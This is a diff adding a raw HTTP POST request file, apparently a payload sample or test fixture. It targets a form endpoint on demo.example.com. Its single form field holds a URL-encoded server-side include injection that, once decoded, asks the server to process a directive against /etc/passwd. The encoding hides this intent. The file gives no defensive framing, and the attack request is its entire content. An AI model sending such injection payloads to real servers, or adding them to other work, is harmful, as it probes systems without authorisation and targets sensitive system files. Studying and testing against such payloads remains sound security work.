@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 102
+Connection: close
+
+input=%3C%21%2D%2D%23%66%73%69%7A%65%20%66%69%6C%65%3D%22%2F%65%74%63%2F%70%61%73%73%77%64%22%2D%2D%3E
